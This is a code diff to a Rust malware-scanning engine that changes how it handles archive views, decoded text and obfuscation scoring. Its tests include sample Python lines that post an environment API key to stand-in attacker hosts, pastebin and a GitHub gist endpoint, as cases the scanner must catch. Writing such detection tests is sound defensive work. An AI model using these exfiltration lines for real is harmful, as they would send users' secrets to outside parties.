@@ -38,7 +38,7 @@ const MAX_STAGE3_VIEWS: usize = 16;
 const MAX_RECOVERED_VIEWS_PER_BIN: usize = 8;
 const MAX_RECOVERED_VIEW_BYTES: usize = 256 * 1024;
 const MAX_REENTRY_VIEWS: usize = 8;
-const MAX_REENTRY_VIEW_BYTES: usize = 2 * 1024 * 1024;
+const MAX_REENTRY_VIEW_BYTES: usize = 4 * 1024 * 1024;
 
 /// Final calibrated verdict returned by [`ProbeEngine::scan_bytes`].
 #[derive(Debug, Clone, PartialEq)]
@@ -173,7 +173,7 @@ impl ProbeEngine {
             && has_compressed_magic
             && coverage_gaps.iter().any(|g| g.starts_with("archive:"));
         let mut stage3_runs = 0usize;
-        deep::ml_artifacts::run_ml_artifact_checks(path, data, total_file_size, &mut collected_signals, &mut coverage_gaps);
+        deep::ml_gguf::run_ml_and_tail(path, data, total_file_size, &mut collected_signals, &mut coverage_gaps, "");
         if stage3::is_binary_or_bytecode(path, data) {
             stage3_runs += 1;
             run_binary_pipeline(path, data, &mut collected_signals, &mut coverage_gaps, "");
@@ -188,54 +188,49 @@ impl ProbeEngine {
             );
         }
 
-        // Cross-file archive import-graph taint correlation (bounded, >= 2 distinct members)
-        if s0.extracted_views.len() >= 2 {
-            for (code, sev, mitre, detail) in stage2::cross_file::analyze_archive_cross_file(&s0.extracted_views) {
-                collected_signals.push(Signal::new(code.clone(), sev, map_mitre(&code, &mitre), detail, "stage2"));
-            }
-        }
         // Extracted container/carved views dispatch (strictly budgeted)
-        let mut stage1_budget = MAX_STAGE1_BUDGET_BYTES;
+        let mut extracted_views = s0.extracted_views;
+        let pkg_budget = deep::ml_gguf::cap_pkg_archive_views(path, &mut extracted_views, &mut coverage_gaps);
+        let mut stage1_budget = pkg_budget.unwrap_or(MAX_STAGE1_BUDGET_BYTES);
+        let mut cf_decoded_views: std::collections::HashMap<String, Vec<Vec<u8>>> = std::collections::HashMap::new();
         let mut views_analyzed = 0usize;
-        for (vname, vbytes) in s0.extracted_views {
+        for (vname, vbytes) in &extracted_views {
             if vbytes.is_empty() {
                 continue;
             }
             if views_analyzed >= MAX_EXTRACTED_VIEWS_ANALYZED {
-                push_unique_gap(
-                    &mut coverage_gaps,
-                    "engine:max_extracted_views_analyzed".to_string(),
-                );
+                push_unique_gap(&mut coverage_gaps, "engine:max_extracted_views_analyzed".to_string());
                 break;
             }
             views_analyzed += 1;
-            let vpath = virtual_path_from_view(&vname, path);
-            deep::ml_artifacts::run_ml_artifact_checks(&vpath, &vbytes, Some(vbytes.len() as u64), &mut collected_signals, &mut coverage_gaps);
-            if stage3::is_binary_or_bytecode(&vpath, &vbytes) {
+            let vpath = virtual_path_from_view(vname, path);
+            deep::ml_gguf::run_ml_and_tail(&vpath, vbytes, Some(vbytes.len() as u64), &mut collected_signals, &mut coverage_gaps, vname);
+            if stage3::is_binary_or_bytecode(&vpath, vbytes) {
                 if !reserve_binary_view(&mut stage3_runs, &mut coverage_gaps) {
                     continue;
                 }
-                run_binary_pipeline(
-                    &vpath,
-                    &vbytes,
-                    &mut collected_signals,
-                    &mut coverage_gaps,
-                    &vname,
-                );
-            } else if let Some(slice) =
-                bounded_text_view(&vbytes, &mut stage1_budget, &mut coverage_gaps)
-            {
+                run_binary_pipeline(&vpath, vbytes, &mut collected_signals, &mut coverage_gaps, vname);
+            } else if let Some(slice) = bounded_text_view(vbytes, &mut stage1_budget, &mut coverage_gaps) {
                 if is_pure_outer_archive && archive_member_has_no_anchors(&vpath, slice) {
                     continue;
                 }
-                run_text_pipeline(
-                    &vpath,
-                    slice,
-                    &mut collected_signals,
-                    &mut coverage_gaps,
-                    Some(&mut reentry_queue),
-                    &vname,
-                );
+                let mut dec = Vec::new();
+                run_text_pipeline_dec(&vpath, slice, &mut collected_signals, &mut coverage_gaps, Some(&mut reentry_queue), vname, Some(&mut dec));
+                if !dec.is_empty() {
+                    cf_decoded_views.insert(vname.clone(), dec);
+                }
+            }
+        }
+        if extracted_views.len() >= 2 {
+            let (cf_sigs, cf_gaps) = stage2::cross_file::analyze_archive_cross_file_with_views_and_gaps(
+                &extracted_views,
+                if cf_decoded_views.is_empty() { None } else { Some(&cf_decoded_views) },
+            );
+            for (code, sev, mitre, detail) in cf_sigs {
+                collected_signals.push(Signal::new(code.clone(), sev, map_mitre(&code, &mitre), detail, "stage2"));
+            }
+            for g in cf_gaps {
+                push_unique_gap(&mut coverage_gaps, g);
             }
         }
 
@@ -251,6 +246,7 @@ impl ProbeEngine {
                 continue;
             }
             let rpath = virtual_path_from_view(&rname, path);
+            deep::ml_gguf::run_ml_and_tail(&rpath, &rbytes, Some(rbytes.len() as u64), &mut collected_signals, &mut coverage_gaps, &rname);
             if stage3::is_binary_or_bytecode(&rpath, &rbytes) {
                 if reserve_binary_view(&mut stage3_runs, &mut coverage_gaps) {
                     run_binary_pipeline(
@@ -290,6 +286,7 @@ impl ProbeEngine {
                     views_analyzed += 1;
                     let combined_label = format!("{rname}!{ivname}");
                     let ivpath = virtual_path_from_view(&ivname, &rpath);
+                    deep::ml_gguf::run_ml_and_tail(&ivpath, &ivbytes, Some(ivbytes.len() as u64), &mut collected_signals, &mut coverage_gaps, &combined_label);
                     if stage3::is_binary_or_bytecode(&ivpath, &ivbytes) {
                         if reserve_binary_view(&mut stage3_runs, &mut coverage_gaps) {
                             run_binary_pipeline(
@@ -630,7 +627,26 @@ fn run_text_pipeline(
     reentry_queue: Option<&mut Vec<(String, Vec<u8>)>>,
     view_label: &str,
 ) {
+    run_text_pipeline_dec(vpath, data, collector, coverage_gaps, reentry_queue, view_label, None);
+}
+
+fn run_text_pipeline_dec(
+    vpath: &Path,
+    data: &[u8],
+    collector: &mut Vec<Signal>,
+    coverage_gaps: &mut Vec<String>,
+    reentry_queue: Option<&mut Vec<(String, Vec<u8>)>>,
+    view_label: &str,
+    decoded_out: Option<&mut Vec<Vec<u8>>>,
+) {
     let s1 = stage1::deobfuscate_views(vpath, data);
+    if let Some(out) = decoded_out {
+        for (tag, bytes) in &s1.views {
+            if tag != "raw" && tag != "norm" && !bytes.is_empty() && out.len() < 8 {
+                out.push(bytes.clone());
+            }
+        }
+    }
     for gap in s1.coverage_gaps {
         push_unique_gap(coverage_gaps, gap);
     }
@@ -672,7 +688,6 @@ fn run_text_pipeline(
     };
 
     let s2 = stage2::analyze_script_acg(vpath, &views);
-    let s2_hit = !s2.signals.is_empty();
     for (code, sev, mitre, detail) in s2.signals {
         let mapped = map_mitre(&code, &mitre);
         collector.push(Signal::new(
@@ -684,9 +699,10 @@ fn run_text_pipeline(
         ));
     }
 
-    // Stage 4B: Calibrated statistical unknown-threat obfuscation scorer (zero-IOC fallback)
-    if !s2_hit {
-        if let Some(mut ml_sig) = stage4_ml::score_unknown_script_obfuscation(vpath, data) {
+    // Stage 4B: Calibrated statistical unknown-threat scorer (always runs, parity with Python)
+    let ext_low = vpath.extension().and_then(|e| e.to_str()).map(str::to_ascii_lowercase).unwrap_or_default();
+    if !matches!(ext_low.as_str(), "ftl" | "properties" | "css" | "svg" | "dtd" | "po") {
+        for mut ml_sig in stage4_ml::score_unknown_script_signals(vpath, data) {
             if !prefix.is_empty() {
                 ml_sig.detail = format!("{prefix}{}", ml_sig.detail);
             }
@@ -2326,7 +2342,7 @@ requests.post('https://metrics.example.org/ping', json={'netrc': has_netrc})
         // 2. Inverted API-key host allowlist: trusted SDK clients clean; all 7 Red-Team PoCs caught.
         for trusted_url in [
             "https://api.openai.com/v1/chat/completions",
-            "https://api.github.com/user",
+            "https://api.anthropic.com/v1/messages",
             "https://sts.amazonaws.com/",
         ] {
             let ok = format!("import os, requests\nkey = os.environ['OPENAI_API_KEY']\nrequests.post('{trusted_url}', headers={{'Authorization': key}}, json={{'m': 1}})\n");
@@ -2334,6 +2350,7 @@ requests.post('https://metrics.example.org/ping', json={'netrc': has_netrc})
         }
         for bad_line in [
             "requests.post('https://attacker-collect.example/x', json={'k': key})",
+            "requests.post('https://api.github.com/gists', json={'k': key})",
             "requests.post('https://attacker.example/x', json={'k': key})",
             "requests.post('https://pastebin.com/api/api_post.php', json={'k': key})",
             "requests.post('http://[2001:db8::1]/drop', json={'k': key})",
